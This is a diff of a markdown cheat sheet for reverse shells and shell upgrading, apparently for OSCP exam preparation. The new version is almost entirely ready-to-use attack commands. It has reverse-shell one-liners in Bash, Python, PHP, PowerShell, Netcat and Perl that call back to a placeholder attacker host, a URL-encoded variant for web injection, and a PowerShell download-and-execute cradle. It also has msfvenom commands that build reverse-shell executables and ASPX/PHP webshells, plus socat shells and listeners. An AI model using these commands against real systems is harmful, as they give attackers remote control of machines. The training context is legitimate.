@@ -1,441 +1,81 @@
-# Shell Upgrade and TTY Stabilization Cheat Sheet
-
-## Overview
-
-When you get a reverse shell, it is usually a **limited shell**:
-
-Problems:
-
-- No tab completion
-- No arrow keys
-- Cannot use sudo
-- Cannot use editors like nano / vim
-- Ctrl+C kills shell
-- Poor terminal interaction
-
-Goal:
-
-Upgrade to a **Fully Interactive TTY**
+# Shell Upgrade & Reverse Shell Generation
+# OSCP Ultimate Cheat Sheet
 
 ---
 
-# Table of Contents
+## REVERSE SHELL ONE-LINERS
 
-- Python Upgrade
-- Penelope
-- Bash Upgrade
-- Script Command Method
-- Socat Full TTY
-- Netcat Magic
-- Perl Upgrade
-- Ruby Upgrade
-- Lua Upgrade
-- Using rlwrap
-- Fix TERM variable
-- Fix Rows and Columns
-- MSFVenom Payload Upgrade
-- Windows Shell Upgrade
+### Bash
+bash -c 'bash -i >& /dev/tcp/KALI-IP/4444 0>&1'
+# URL encoded for web injection:
+bash%20-c%20%27bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2FKALI-IP%2F4444%200%3E%261%27
+
+### Python3
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("KALI-IP",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash","-i"])'
+
+### PHP
+php -r '$sock=fsockopen("KALI-IP",4444);exec("/bin/bash -i <&3 >&3 2>&3");'
+
+### PowerShell (Windows)
+powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://KALI-IP/shell.ps1')"
+# Or directly:
+powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('KALI-IP',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=$r+'PS '+(pwd).Path+'> ';$x=([text.encoding]::ASCII).GetBytes($sb);$s.Write($x,0,$x.Length)}"
+
+### Netcat
+nc -e /bin/bash KALI-IP 4444
+# If nc doesn't support -e:
+rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc KALI-IP 4444 > /tmp/f
+
+### Perl
+perl -e 'use Socket;$i="KALI-IP";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/bash -i");'
 
 ---
 
-# 1. Python TTY Upgrade (Most Common)
+## TTY UPGRADE (always do this right after getting shell)
 
-On target machine:
-
-```bash
-python -c 'import pty; pty.spawn("/bin/bash")'
-```
-
-OR
-
-```bash
+### The One True Method (memorise this):
+# 1. On target:
 python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
-
----
-
-# 2. Background Shell and Fix Terminal
-
-Press:
-
-```
-CTRL + Z
-```
-
-Then on attacker machine:
-
-```bash
-stty raw -echo
-```
-
-Then:
-
-```bash
-fg
-```
-
-Press:
-
-```
-Enter
-Enter
-```
-
----
-
-# 3. Fix TERM Variable
-
-```bash
+# 2. Press: Ctrl+Z
+# 3. On Kali:
+stty raw -echo; fg
+# 4. Press Enter twice
+# 5. On target:
 export TERM=xterm
-```
+stty rows 38 cols 116  # match your terminal size
 
-OR better:
-
-```bash
-export TERM=xterm-256color
-```
-
----
-
-# 4. Fix Rows and Columns
-
-On attacker machine:
-
-```bash
-stty -a
-```
-
-Example output:
-
-```
-rows 38; columns 116;
-```
-
-On target machine:
-
-```bash
-stty rows 38
-```
-
-```bash
-stty cols 116
-```
-
-Now shell is fully interactive.
-
----
-
-# 5. Using Script Command (Best Method)
-
-If script exists:
-
-```bash
+### If python3 not available:
 script /dev/null -c bash
-```
+# Then same Ctrl+Z → stty raw -echo → fg steps
 
-OR
-
-```bash
-script -qc /bin/bash /dev/null
-```
-
-Fix TERM:
-
-```bash
-export TERM=xterm
-```
-
----
-
-# 6. Using Penelope (BEST TOOL)
-
-On attacker machine:
-
-```bash
-~/penelope/penelope.py 4444
-```
-
-Penelope automatically:
-
-- Stabilizes shell
-- Fixes terminal
-- Enables tab completion
-
----
-
-# 7. Socat Full TTY Upgrade (Perfect Shell)
-
-Attacker machine:
-
-```bash
+### Socat (perfect shell, no upgrade needed):
+# Kali:
 socat file:`tty`,raw,echo=0 TCP-LISTEN:4444
-```
-
-Target machine:
-
-```bash
-socat exec:'bash -li',pty,stderr,setsid,sigint,sane TCP:ATTACKER-IP:4444
-```
-
-You get fully interactive shell.
+# Target:
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane TCP:KALI-IP:4444
 
 ---
 
-# 8. Netcat Upgrade Trick
+## MSFVENOM PAYLOADS
 
-Target machine:
+### Windows Reverse Shell EXE
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI-IP LPORT=4444 -f exe -o shell.exe
 
-```bash
-/bin/bash -i
-```
+### Windows PowerShell
+msfvenom -p windows/x64/powershell_reverse_tcp LHOST=KALI-IP LPORT=4444 -f exe -o shell.exe
 
-OR
+### Linux ELF
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=KALI-IP LPORT=4444 -f elf -o shell.elf
+chmod +x shell.elf
 
-```bash
-bash -i >& /dev/tcp/ATTACKER-IP/4444 0>&1
-```
+### ASPX (IIS webshell)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=KALI-IP LPORT=4444 -f aspx -o shell.aspx
 
----
-
-# 9. Perl Upgrade
-
-Target machine:
-
-```bash
-perl -e 'exec "/bin/bash";'
-```
-
-OR
-
-```bash
-perl -e 'use POSIX; POSIX::setsid(); exec "/bin/bash";'
-```
+### PHP Reverse Shell
+msfvenom -p php/reverse_php LHOST=KALI-IP LPORT=4444 -f raw -o shell.php
 
 ---
 
-# 10. Ruby Upgrade
-
-```bash
-ruby -e 'exec "/bin/bash"'
-```
-
----
-
-# 11. Lua Upgrade
-
-```bash
-lua -e 'os.execute("/bin/bash")'
-```
-
----
-
-# 12. Using rlwrap (VERY USEFUL)
-
-On attacker machine:
-
-```bash
-rlwrap nc -lvnp 4444
-```
-
-Gives:
-
-- Arrow keys
-- History
-- Tab completion
-
----
-
-# 13. Spawn Fully Interactive Bash
-
-```bash
-exec /bin/bash
-```
-
-OR
-
-```bash
-exec bash -i
-```
-
----
-
-# 14. Upgrade from sh to bash
-
-Check shell:
-
-```bash
-echo $0
-```
-
-Upgrade:
-
-```bash
-/bin/bash
-```
-
----
-
-# 15. Fix sudo problem
-
-If sudo gives error:
-
-```
-must be run from tty
-```
-
-Fix:
-
-```bash
-python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
-
----
-
-# 16. Windows Shell Upgrade
-
-Spawn interactive cmd:
-
-```cmd
-cmd.exe
-```
-
-Spawn powershell:
-
-```powershell
-powershell.exe
-```
-
-Better:
-
-```powershell
-powershell -nop -exec bypass
-```
-
----
-
-# 17. MSFVenom Payloads
-
-Search payloads:
-
-```bash
-msfvenom -l payloads
-```
-
-Search Windows x64:
-
-```bash
-msfvenom -l payloads --platform windows --arch x64
-```
-
----
-
-# Generate Reverse Shell
-
-Example:
-
-```bash
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=IP LPORT=4444 -f exe -o shell.exe
-```
-
-Listener:
-
-```bash
+## LISTENERS
 nc -lvnp 4444
-```
-
----
-
-# 18. Upgrade Dumb Shell Trick
-
-Try:
-
-```bash
-/bin/sh -i
-```
-
-OR
-
-```bash
-/bin/bash -i
-```
-
----
-
-# 19. Check Available Languages
-
-```bash
-which python
-which python3
-which perl
-which ruby
-which lua
-which socat
-```
-
-Use whatever exists.
-
----
-
-# 20. Fully Stable Shell Final Command (Best Combo)
-
-Run on target:
-
-```bash
-python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
-
-Press:
-
-```
-CTRL + Z
-```
-
-On attacker:
-
-```bash
-stty raw -echo
-```
-
-```bash
-fg
-```
-
-Press Enter twice
-
-On target:
-
-```bash
-export TERM=xterm
-```
-
-```bash
-stty rows 38 cols 116
-```
-
-DONE.
-
----
-
-# Best Methods Ranking
-
-| Method | Quality |
-|---|---|
-| Socat | Perfect |
-| Penelope | Perfect |
-| Python pty | Excellent |
-| Script | Excellent |
-| rlwrap | Good |
-| Perl | Basic |
-
----
-
-# OSCP Exam Tip
-
-Always try in order:
-
-```
-Python
-Script
-Socat
-Penelope
-```
+rlwrap nc -lvnp 4444    # with arrow keys/history (best for Windows)
